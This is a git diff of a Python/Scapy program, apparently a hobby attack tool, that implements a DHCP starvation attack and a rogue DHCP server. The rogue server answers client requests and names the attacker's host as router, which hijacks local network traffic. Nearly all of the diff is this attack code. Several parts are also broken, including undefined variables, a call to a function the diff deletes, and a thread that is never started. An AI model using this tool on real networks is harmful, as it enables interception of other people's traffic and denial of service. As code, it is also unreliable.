@@ -2,7 +2,8 @@ from scapy.layers.inet import IP, UDP
 from scapy.layers.dhcp import DHCP, BOOTP
 from scapy.all import conf, get_if_hwaddr, AsyncSniffer
 from scapy.sendrecv import sr1, sniff, send
-from ...utils import utilities, config 
+from utils import utilities, config 
+import rogue.utils.rogue_config as rogue_config
 import random
 import ipaddress
 import secrets
@@ -10,8 +11,10 @@ import threading
 
 
 
+
+
 """---UTILITY FUNCTIONS---
-These are just basic bitch helper functions, not flasy but they work
+These are just basic bitch helper functions, not flashy but they work
 """
 def check_xid(packet, expected_xid):
     return BOOTP in packet and packet[BOOTP].xid == expected_xid
@@ -24,15 +27,13 @@ def generate_random_mac():
     #make it a mac string
     return ":".join(f"{byte:02x}" for byte in mac)
 
-def get_shared_hosts(dict_a, dict_b):
-    shared_hosts = {}
-    #First checks if key is present in second dict, then checks if the value corresponding is the same
-    #If so, it adds it to our shared dictionary and returns it 
-    for key, val in dict_a.items():
-        if key in dict_b:
-            if dict_b[key] == val: 
-                shared_hosts[key] = val
-    return shared_hosts
+def update_starve_targets(acknowledgements, host_list):
+    successful_acks = 0
+    for mac, xid in acknowledgements: 
+        if mac in host_list and host_list[mac] == val:
+            host_list.pop()
+            successful_acks += 1
+
 
 def offer_to_request(packet):
     #build ether and IP to be broadcast and builds appropriate UDP layer
@@ -69,8 +70,21 @@ def generate_host_list(number_of_hosts):
             random_mac = generate_random_mac()
             random_xid = random.getrandbits(32)
             
-        random_hosts.add((random_mac, random_xid))
+        random_hosts[random_mac] = random_xid
     return random_hosts
+
+def build_dhcp_from_params(client_dhcp, user_prefs=[]):
+    new_dhcp = DHCP()
+    for option in client_dhcp: 
+        if isinstance(option, tuple):
+            if option[0] == "message-type":
+                match option[1]:
+                    case "discover":
+                        new_DHCP.options[0] = ("message-type", "offer")
+                    case "request":
+                        new_DHCP.options[0] = ("message-type", "acknowledgement")
+            elif option[0] == "client_id":
+                new_DHCP.options.add("client-id", option[1])
 
 
 """---PRN/FILTER FUNCTIONS---
@@ -108,36 +122,44 @@ The latter of which is a name I 100% made up. Ill find the real name eventually 
 def dhcp_starve_loop(server, sub, random_discover, random_hosts):
     retry = 0
     acknowledgements = {}
-    unanswered_hosts = {}
-    while retry < config.DHCP_STARVE_RETRY and unanswered_hosts > 0: 
+    while retry < rogue_config.DHCP_STARVE_RETRY: 
         utilities.print_info("Initiating DHCP starvation for server at {server_ip} and subnet {subnet}")
-        
+
+        #Start the response sniffer in a separate thread first before firing off the discover requests 
         response_sniffer = AsyncSniffer(prn= lambda pkt: starve_sniff_offack(pkt, random_hosts, acknowledgements))
         response_sniffer.start()
-        target_hosts = random_hosts if len(unanswered_hosts) == 0 else unanswered_hosts 
-        for mac, xid in target_hosts.items(): 
+
+        for mac, xid in random_hosts.items(): 
             #fill out the bootp info for the hosts 
             random_discover[BOOTP].chaddr = mac
             random_discover[BOOTP].xid = xid
-            jitter = random.uniform(0,config.STARVE_JITTER_MAX)
+            jitter = random.uniform(0,rogue_config.STARVE_JITTER_MAX)
             time.sleep(jitter)
             sendp(random_discover)
-        time.sleep(config.DHCP_STARVE_TIMEOUT)
+
+        #Pause the main thread for a config set time limit before retrying 
+        time.sleep(rogue_config.DHCP_STARVE_TIMEOUT)
+        response_sniffer.stop()
         answered_hosts = get_shared_hosts(random_hosts, acknowledgements)
         if returned_hosts != random_hosts: 
             retry += 1
-            retries_left = config.DHCP_STARVE_RETRY - retry
+            retries_left = rogue_config.DHCP_STARVE_RETRY - retry
             print(f"{len(returned_hosts)} hosts acknowledged out of {len(random_hosts)}, {retries_left} attempts to remaining...")
-            #TODO: populate unasnwered hosts to try those later 
+            for host_mac, host_xid in random_hosts.items():
+                if host_mac not in returned_hosts:
+                    unanswered_hosts[host_mac] = host_xid
 
 
 
 
 
 """---MAIN THREAD/FUNCTION
-This is where the party starts ;) The rogue server is spun up and begins listening"""
-
-def start_rogue_dhcp(router_ip=device_ip, server_ip=device_ip, dns_ip=device_ip, interface=conf.iface, lease_time=config.DAY_LEASE, starve=False):
+This is where the party starts ;) 
+We check our flags to see if we need to spin up a starvation thread
+Then the rogue server is spun up and begins listeninggg"""
+device_ip = None
+subnet = None
+def start_rogue_dhcp(router_ip=device_ip, server_ip=device_ip, dns_ip=device_ip, interface=conf.iface, lease_time=rogue_config.DAY_LEASE, starve=False):
     device_ip = utilities.get_ip(interface)
     subnet = utilities.get_subnetmask(interface)
 
@@ -183,65 +205,113 @@ def start_rogue_dhcp(router_ip=device_ip, server_ip=device_ip, dns_ip=device_ip,
 
         server_offer = discover_sniff[-1]
 
-        if server_offer.haslayer("IP"):
+        if server_offer.haslayer(IP) and server_offer.haslayer(DHCP):
             responder_ip = server_offer[IP].src
-            server_ip = server_offer[DHCP].getopt("")
-            utilities.print_info(f"DHCP server discovered at IP {server_ip}")
+            server_ip = None
+            try:
+                server_ip = server_offer[DHCP].getopt("server_id")
+                utilities.print_info(f"DHCP server discovered at IP {server_ip}")
+
+            except AttributeError:
+                utilities.print_warning("The DHCP offer packet seems malformed, no server_id attribute found in the DHCP layer...")
+                utilities.print_warning(f"Defaulting to the responding devices IP ({responder_ip}), though this may be a relay.")
         else:
-            utilities.print_warning("DHCP server response is malformed, starvation unavailable. Try running the tool again.")
+            utilities.print_warning("DHCP server response is critically malformed, starvation unavailable. Try running the tool again.")
             utilities.print_warning("Proceeding with normal rogue server...")
             starve = False
 
-        if starve:
-            # We just reuse the dhcp_bait packet as the packet to be sent in the starvation attack
-            # The mac and xids are modified within the main send loop so this is fine, its like a template and saves memory
-            net = ipaddress.IPv4Network(f"{server_ip}/{subnet}", strict=False)
-            available_ips = net.num_addresses() - 2
+        
+        # We just reuse the dhcp_bait packet as the packet to be sent in the starvation attack
+        # The mac and xids are modified within the main send loop so this is fine, its like a template and saves memory
+        net = ipaddress.IPv4Network(f"{server_ip}/{subnet}", strict=False)
+        available_ips = net.num_addresses() - 2
 
-            # Per RFC standards 31 and 32 networks have 1 and 2 available hosts respectively
-            if net.prefix != 31 and net.prefix != 32 and net.num_addresses > 255:
-                utilities.print_warning("This network seems large, if starvation is taking a while try reducing the jitter.")
-                utilities.print_warning("You can do this by modifying the STARVE_JITTER_MAX variable in src/utils/config.py")
+        # Per RFC standards 31 and 32 networks have 1 and 2 available hosts respectively
+        if net.prefix != 31 and net.prefix != 32 and net.num_addresses > 255:
+            utilities.print_warning("This network seems large, if starvation is taking a while try reducing the jitter.")
+            utilities.print_warning("You can do this by modifying the STARVE_JITTER_MAX variable in src/rogue/utils/rogue_config.py")
 
-            random_leases = generate_host_list(available_ips)
-            dhcp_starve_loop(server_ip, subnet, dhcp_bait, )
+        random_leases = generate_host_list(available_ips)
+        random_leases_copy = dict(random_leases)
+        starve_thread = threading.Thread(target=dhcp_starve_loop, args=(server_ip, subnet, dhcp_bait, random_leases))
 
-    utilities.print_info("Starting listener for DHCPDISCOVER...")
 
-    captured_packetts = sniff(
-        filter="udp and port 67",
-        stop_filter=detect_discover
-    )
+    """---MAIN ROGUE SERVER BEHAVIOR STARTS HERE-----"""
 
-    if captured_packets:
-        dhcp_discover = captured_packets[-1]
-        utilities.print_info("DHCPDISCOVER detected from host at " + dhcp_discover[IP].src)
+    #We open up a persistant socket with a BOOTP bpf filter to prevent reopening a new socket every time a packet is sent
+    sock = conf.L2listen(iface=interface, filter="udp and (port 67 or port 68)")
+    if interface == conf.iface:
+        interface = str(interface)
+    server_ip = utilities.get_ip(interface)
+    subnet = utilities.get_subnetmask(server_ip)
+    
 
-        if dhcp_discover[IP].src != "0.0.0.0":
-            target_ip = dhcp_discover[IP].src
-        else:
-            target_ip = "255.255.255.255"
+    lease_time = rogue_config.DAY_LEASE
+    dns_ip = "8.8.8.8"
+    net = ipaddress.IPv4Network(f"{server_ip}/{subnet}", strict=False)
+    excluded_ips = set()
+    host_list = {}
 
-        dhcp_offer = (
-            Ether(dst="ff:ff:ff:ff:ff:ff") /
-            IP(src=device_ip, dst="255.255.255.255") /
-            UDP(sport=67, dport=68) /
-            BOOTP(
-                op=2,
-                xid=dhcp_discover[BOOTP].xid,
-                chaddr=dhcp_discover[BOOTP].chaddr,
-                yiaddr="192.168.1.100"
-            ) /
-            DHCP(options=[
-                ("message-type", "offer"),
+    #Nested prn= function for handling DHCP responses, this is because Scapy only natively allows packet as its arguments
+    #By defining it here we allow our above variables to be in scope, big headache avoider but wish that scapy would allow user parameters like libpcap
+    #or similar libraries 
+    def handle_response(packet):
+        if not packet.haslayer(DHCP) or not packet.haslayer(BOOTP):
+            return 
+        if packet[BOOTP].chaddr in random_leases_copy: 
+            return
+        base_layer = Ether(dst="ff:ff:ff:ff:ff:ff")/IP(dst="0.0.0.0")/UDP(sport=67, dport=68)/BOOTP(siaddr=server_ip, htype=2, hlen=6)
+        dhcp_layer = DHCP(options=[
+                ("message-type", ""),
                 ("server_id", server_ip),
-                ("router", router_ip),
+                ("router", server_ip),
                 ("name_server", dns_ip),
                 ("subnet_mask", subnet),
                 ("lease_time", lease_time),
                 "end"
-            ])
-        )
-
-        utilities.print_info("Sending DHCPOFFER...")
-        dhcp_request = srp1(dhcp_offer)
+                ])
+        #Modify the transaction ID and mac address to match the detected client
+        base_layer[BOOTP].xid = packet[BOOTP].xid
+        base_layer[BOOTP].chaddr = packet[BOOTP].chaddr
+        packet_mac = packet[BOOTP].chaddr
+        for option in packet[DHCP].options: 
+            if isinstance(option, tuple): 
+                if option[0] == "message-type": 
+                    match option[1]:
+                        case 1 | "discover":
+                            dhcp_layer.options[0] = ("message-type", "offer")
+                            #Generate a random IP on the subnet and lease it out
+                            base_layer[BOOTP].yiaddr = generate_random_ip(net, excluded_ips, packet[BOOTP].chaddr, host_list)
+                            
+                        case 3 | "request":
+                            dhcp_layer.options[0] = ("message-type", "acknowledgement")
+                            #Check if we were the ones who sent the offer, if so, modify the yiaddr with the random IP we generated earlier
+                            if packet_mac in host_list:
+                                base_layer[BOOTP].yiaddr = host_list[packet_mac]
+                            else: 
+                                #If not, attempt to find the requested IP field and switch the yiaddr field to that
+                                for opt in packet[DHCP].options: 
+                                    if isinstance(opt, tuple):
+                                        if opt[0] == "requested_ip":
+                                            base_layer[BOOTP].yiaddr = opt[1]
+                            if base_layer[BOOTP].yiaddr == "0.0.0.0":
+                                if packet.haslayer(IP):
+                                    print(f"Request received but could not determine relevant yiaddr field. Host IP: {packet[IP].src}, skipping acknowledgement..")
+                                return 
+                        case _: 
+                            return
+                    complete_packet = base_layer/dhcp_layer
+                    print(f"Host disovered at {packet[BOOTP].chaddr} and replied to, packet info listed below!")
+                    complete_packet.show()
+                    sendp(complete_packet)
+        
+    try: 
+        sniff(opened_socket=sock, prn=handle_response, store=False)
+    except PermissionError:
+        utilities.print_error("Tanuki Rogue must be run as root/admin, try using sudo or run the program in an adminstrator shell.")
+    except KeyboardInterrupt:
+        utilities.print_info("Ctrl+C detected, closing gracefully...")
+    finally:
+        sock.close()
+        starve_thread.join()
+start_rogue_dhcp(interface="enp0s13f0u1")
